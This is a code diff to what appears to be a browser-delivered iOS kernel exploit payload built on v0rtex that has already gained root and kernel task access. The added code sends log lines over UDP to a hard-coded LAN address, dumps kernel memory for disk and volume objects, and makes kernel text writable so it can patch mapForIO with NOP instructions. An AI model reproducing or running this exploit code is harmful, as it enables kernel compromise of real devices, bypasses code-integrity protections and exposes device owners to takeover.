@@ -12,6 +12,7 @@
 #import <CommonCrypto/CommonDigest.h>
 #include <sys/socket.h>
 #include <netinet/in.h>
+#include <sys/select.h>
 #import "v0rtex.h"
 #import "offsets.h"
 
@@ -38,6 +39,12 @@ extern char **environ;
    registry thinks the write state is, without touching the kernel. */
 #ifndef TESSERA_IOPROBE
 #define TESSERA_IOPROBE 0
+#endif
+#ifndef TESSERA_CHAINPROBE
+#define TESSERA_CHAINPROBE 0
+#endif
+#ifndef TESSERA_TEXTPATCH
+#define TESSERA_TEXTPATCH 1
 #endif
 static int kvread32(task_t, kptr_t, uint32_t *);
 static int kvwrite32(task_t, kptr_t, uint32_t);
@@ -427,11 +434,34 @@ static void tf_write(char *path, const char *body, int len, int mode)
 
 extern void syslog(int pri, const char *fmt, ...);
 
+/* Reliable diagnostic channel: the page itself talks to <LAN-IP>:8000
+   (same origin, so the WebContent sandbox allows it).  Sending each TESS
+   line as a GET lands it in the Mac's httpd log immediately, independent of
+   the USB syslog stream, and survives a panic/reboot. */
+static void tf_netlog(const char *line)
+{
+    /* UDP: no handshake, no listen backlog, no blocking.  The exploit
+       already uses UDP sockets in WebContent, and datagrams still leave the
+       device while the kernel is dying, so the Mac keeps the record even if
+       the next jprobe step panics. */
+    int fd = socket(AF_INET, SOCK_DGRAM, 0);
+    if (fd < 0) return;
+    struct sockaddr_in sa;
+    memset(&sa, 0, sizeof sa);
+    sa.sin_len = sizeof sa;
+    sa.sin_family = AF_INET;
+    sa.sin_port = htons(9999);
+    sa.sin_addr.s_addr = htonl(0xC0A808F9u);   /* <LAN-IP> */
+    (void)sendto(fd, line, strlen(line), 0, (struct sockaddr *)&sa, sizeof sa);
+    close(fd);
+}
+
 static void tf_mlog(const char *line)
 {
     /* syslog is the reliable channel: the file below can become unwritable
        (root-owned / sandboxed) and then every stage goes silent. */
     syslog(3, "TESS %s", line);
+    tf_netlog(line);
     /* the old path is root-owned and no longer writable from the payload;
        fall back to files mobile can create */
     static const char *paths[] = {
@@ -1559,6 +1589,94 @@ static void tf_ioprobe_all(void)
 }
 #endif
 
+#if TESSERA_CHAINPROBE
+static void tf_chainprobe(uint32_t tp)
+{
+    char l[260], bsd[64];
+    io_iterator_t it = 0;
+    if (IOServiceGetMatchingServices(kIOMasterPortDefault,
+            IOServiceMatching("IOMedia"), &it) != KERN_SUCCESS) return;
+    io_service_t m;
+    while ((m = IOIteratorNext(it))) {
+        bsd[0] = 0;
+        CFStringRef key = CFStringCreateWithCString(kCFAllocatorDefault, "BSD Name", TESSERA_CFUTF8);
+        if (key) {
+            CFTypeRef v = IORegistryEntryCreateCFProperty(m, key, kCFAllocatorDefault, 0);
+            if (v) {
+                if (CFGetTypeID(v) == CFStringGetTypeID())
+                    CFStringGetCString(v, bsd, sizeof bsd, TESSERA_CFUTF8);
+                CFRelease(v);
+            }
+            CFRelease(key);
+        }
+        if (strcmp(bsd, "disk0s1s1") != 0 && strcmp(bsd, "disk0s1s2") != 0) {
+            IOObjectRelease(m);
+            continue;
+        }
+        uintptr_t pk = find_port(m, task_self_addr());
+        uint32_t obj = pk >= 0x80000000u ? (uint32_t)kread_uintptr(pk + 0x48) : 0;
+        snprintf(l, sizeof l, "chainprobe %s obj=0x%x", bsd, obj);
+        tf_mlog(l);
+        if (obj >= 0x80000000u) {
+            unsigned char mb[0x120];
+            memset(mb, 0, sizeof mb);
+            if (kread(obj, mb, sizeof mb) == (size_t)sizeof mb) {
+                for (int row = 0; row < 0x120; row += 16) {
+                    snprintf(l, sizeof l,
+                             "chainprobe %s %02x: %02x%02x%02x%02x %02x%02x%02x%02x %02x%02x%02x%02x %02x%02x%02x%02x",
+                             bsd, row, mb[row],mb[row+1],mb[row+2],mb[row+3],
+                             mb[row+4],mb[row+5],mb[row+6],mb[row+7],
+                             mb[row+8],mb[row+9],mb[row+10],mb[row+11],
+                             mb[row+12],mb[row+13],mb[row+14],mb[row+15]);
+                    tf_mlog(l);
+                }
+            }
+        }
+        io_service_t cur = m;   /* retained handle */
+        for (int d = 0; d < 6 && cur; d++) {
+            char cls[128];
+            memset(cls, 0, sizeof cls);
+            IOObjectGetClass(cur, cls);
+            uint32_t o = 0;
+            uintptr_t p2 = find_port(cur, task_self_addr());
+            if (p2 >= 0x80000000u) o = (uint32_t)kread_uintptr(p2 + 0x48);
+            snprintf(l, sizeof l, "chainprobe %s d=%d cls='%s' obj=0x%x", bsd, d, cls, o);
+            tf_mlog(l);
+            if (o >= 0x80000000u &&
+                (strstr(cls, "Volume") || strstr(cls, "LwVM") || strstr(cls, "Partition"))) {
+                uint32_t vo = 0;
+                if (kvread32(tp, o + 0x104, &vo) == 0 && vo >= 0x80000000u) {
+                    unsigned char vb[0x80];
+                    memset(vb, 0, sizeof vb);
+                    if (kread(vo, vb, sizeof vb) == (size_t)sizeof vb) {
+                        snprintf(l, sizeof l, "chainprobe %s d=%d vol=0x%x b20=%u vt=%08x",
+                                 bsd, d, vo, vb[0x20], *(uint32_t *)vb);
+                        tf_mlog(l);
+                        for (int row = 0; row < 0x80; row += 16) {
+                            snprintf(l, sizeof l,
+                                     "chainprobe vol %s %02x: %02x%02x%02x%02x %02x%02x%02x%02x %02x%02x%02x%02x %02x%02x%02x%02x",
+                                     bsd, row, vb[row],vb[row+1],vb[row+2],vb[row+3],
+                                     vb[row+4],vb[row+5],vb[row+6],vb[row+7],
+                                     vb[row+8],vb[row+9],vb[row+10],vb[row+11],
+                                     vb[row+12],vb[row+13],vb[row+14],vb[row+15]);
+                            tf_mlog(l);
+                        }
+                    }
+                }
+            }
+            io_service_t par = 0;
+            kern_return_t gr = IORegistryEntryGetParentEntry(cur, "IOService", &par);
+            IOObjectRelease(cur);
+            cur = 0;
+            if (gr != KERN_SUCCESS) break;
+            cur = par;
+        }
+        if (cur) IOObjectRelease(cur);
+    }
+    IOObjectRelease(it);
+}
+#endif
+
 __attribute__((visibility("default")))
 int tessera_run(unsigned char *data, unsigned len)
 {
@@ -1581,6 +1699,37 @@ int tessera_run(unsigned char *data, unsigned len)
     if (getuid() != 0 || geteuid() != 0) return tf_fail(-3, "root-credentials");
     tf_mark("root", "post");
     tf_mlog("phase root: tfp0, kernel credentials, and root mount verified");
+#if TESSERA_TEXTPATCH
+    {
+        char l[200];
+        uint32_t ks = kslide_of(kb);
+        kern_return_t p1 = mach_vm_protect(tp, (mach_vm_address_t)(ks + 0x80cca000u),
+                                           0x1000, 0, 7);
+        kern_return_t p2 = mach_vm_protect(tp, (mach_vm_address_t)(ks + 0x80103000u),
+                                           0x1000, 0, 7);
+        snprintf(l, sizeof l, "textpatch: protect prelink=0x%x ktext=0x%x slide=0x%x",
+                 p1, p2, ks);
+        tf_mlog(l);
+        if (p1 == KERN_SUCCESS) {
+            int w1 = kwrite32(tp, kb, P_MAPFORIO + 4, 0xbf00bf00u);
+            int w2 = kwrite32(tp, kb, P_MAPFORIO, 0xbf002000u);
+            uint32_t r0 = 0, r4 = 0;
+            kread32(tp, kb, P_MAPFORIO, &r0);
+            kread32(tp, kb, P_MAPFORIO + 4, &r4);
+            snprintf(l, sizeof l, "textpatch: mapForIO w=%d/%d now=%08x %08x", w1, w2, r0, r4);
+            tf_mlog(l);
+        } else {
+            tf_mlog("textpatch: prelinked text is not protectable; data route required");
+        }
+    }
+#endif
+#if TESSERA_CHAINPROBE
+    tf_mlog("chainprobe: begin");
+    tf_chainprobe((uint32_t)tp);
+    tf_mlog("chainprobe: done; holding 15s");
+    sleep(15);
+    while (1) sleep(1);
+#endif
 
     const char *tmp = getenv("TMPDIR");
     if (!tmp) tmp = "/tmp/";
